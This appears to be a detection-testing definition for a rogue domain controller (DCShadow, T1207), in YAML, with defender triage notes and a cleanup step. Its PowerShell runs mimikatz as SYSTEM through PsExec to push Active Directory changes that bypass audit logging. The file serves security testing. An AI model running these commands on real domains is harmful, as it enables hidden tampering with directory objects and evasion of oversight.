@@ -1,0 +1,106 @@
+attack_technique: T1207
+display_name: Rogue Domain Controller
+tactics:
+  - defense-impairment
+description: Adversaries register a rogue domain controller (DCShadow) and push changes through replication, so
+  the changes skip normal auditing.
+defenses:
+  - Alerting on new nTDSDSA objects and DC SPNs on non-DC computers.
+  - Monitoring DRSUAPI replication from hosts that are not DCs.
+tests:
+  - id: 55879799-cbca-4355-9f8d-f6aefd3b8f4f
+    name: Attribute changed through a rogue domain controller with mimikatz DCShadow
+    description: Starts mimikatz as SYSTEM with PsExec to register a temporary rogue domain controller (lsadump::dcshadow),
+      then pushes an attribute change for a lab account through replication with lsadump::dcshadow /push, bypassing
+      normal change logging.
+    source:
+      type: art
+      art_guid: 0f4c5eb0-98a0-4496-9c3d-656b4f2bc8f6
+      art_name: DCShadow (Active Directory)
+      changes: The object has no default and the change needs confirm_domain_change=yes (ART's default object is bruce.wayne);
+        the attribute defaults to description, whose old value is saved and put back (ART sets badPwdCount to 9999,
+        which cannot be restored); mimikatz and PsExec come from the hash-pinned manifest; the test waits for the
+        SYSTEM mimikatz itself (ART waits on a variable that is never set) and its cleanup is a stray Hello World
+        script; success checks the attribute now holds the new value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      object:
+        description: sAMAccountName of the lab object to change. Required.
+        type: string
+        default: ''
+      attribute:
+        description: Attribute to change.
+        type: string
+        default: description
+      value:
+        description: New value.
+        type: string
+        default: SimTest T1207 DCShadow
+      confirm_domain_change:
+        description: Set to yes to change the object through DCShadow.
+        type: string
+        default: 'no'
+    dependencies:
+      - tool: mimikatz
+      - tool: psexec
+      - check: |-
+          $cs = Get-CimInstance Win32_ComputerSystem
+          if (-not $cs.PartOfDomain -or (Get-CimInstance Win32_OperatingSystem).ProductType -eq 2 -or -not "#{object}") { exit 1 }
+          try { Import-Module ActiveDirectory -ErrorAction Stop; if (Get-ADObject -LDAPFilter "(sAMAccountName=#{object})") { exit 0 } else { exit 1 } } catch { exit 1 }
+        shell: powershell
+        description: A domain member (not a DC) with the AD module, running as a domain admin, and the object exists
+    execute:
+      shell: powershell
+      command: |
+        if ("#{confirm_domain_change}" -ne "yes") { Write-Error "set confirm_domain_change=yes to change the object through DCShadow"; exit 1 }
+        Import-Module ActiveDirectory -ErrorAction Stop
+        $u = Get-ADObject -LDAPFilter "(sAMAccountName=#{object})" -Properties "#{attribute}"
+        if (-not $u) { exit 1 }
+        @{ dn = $u.DistinguishedName; old = [string]$u."#{attribute}" } | ConvertTo-Json | Set-Content "$env:TEMP\simtest-T1207.json"
+        Remove-Item "C:\Windows\Temp\simtest-T1207-dcshadow.log" -ErrorAction SilentlyContinue
+        $before = @(Get-Process -Name mimikatz -ErrorAction SilentlyContinue | ForEach-Object Id)
+        & "#{tool:psexec}" -accepteula -nobanner -d -s "#{tool:mimikatz}" "log C:\Windows\Temp\simtest-T1207-dcshadow.log" "lsadump::dcshadow /object:#{object} /attribute:#{attribute} /value:#{value}" "exit" 2>&1 | Out-Null
+        Start-Sleep -Seconds 10
+        & "#{tool:mimikatz}" "lsadump::dcshadow /push" "exit"
+        $srv = @(Get-Process -Name mimikatz -ErrorAction SilentlyContinue | Where-Object { $before -notcontains $_.Id })
+        if ($srv) { $srv | Wait-Process -Timeout 120 -ErrorAction SilentlyContinue }
+        Get-Content "C:\Windows\Temp\simtest-T1207-dcshadow.log" -ErrorAction SilentlyContinue
+        $now = [string](Get-ADObject $u.DistinguishedName -Properties "#{attribute}")."#{attribute}"
+        Write-Output "#{attribute} is now: $now"
+        if ($now -ne "#{value}") { exit 1 }
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The object's attribute holds the pushed value.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-T1207-dcshadow.log" -ErrorAction SilentlyContinue
+        if (-not (Test-Path "$env:TEMP\simtest-T1207.json")) { exit 0 }
+        $s = Get-Content "$env:TEMP\simtest-T1207.json" | ConvertFrom-Json
+        Import-Module ActiveDirectory
+        if ($s.old) { Set-ADObject $s.dn -Replace @{ "#{attribute}" = $s.old } } else { Set-ADObject $s.dn -Clear "#{attribute}" }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1207.json")) { exit 0 }
+        $s = Get-Content "$env:TEMP\simtest-T1207.json" | ConvertFrom-Json
+        Import-Module ActiveDirectory
+        $now = [string](Get-ADObject $s.dn -Properties "#{attribute}")."#{attribute}"
+        if ($now -ne [string]$s.old) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1207.json" -Force
+        exit 0
+    analyst_notes:
+      triage: New server and nTDSDSA objects under CN=Sites appearing briefly, SPNs for GC/ and E3514235-4B06-11D1-AB04-00C04FC2DCD2
+        added to a workstation's computer account, replication (DRSUAPI) from a host that is not a DC, and attribute
+        changes with no matching 5136 event.
+      false_positives: None expected; only real domain controllers should replicate changes.
+    references:
+      - https://attack.mitre.org/techniques/T1207/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1207/T1207.yaml
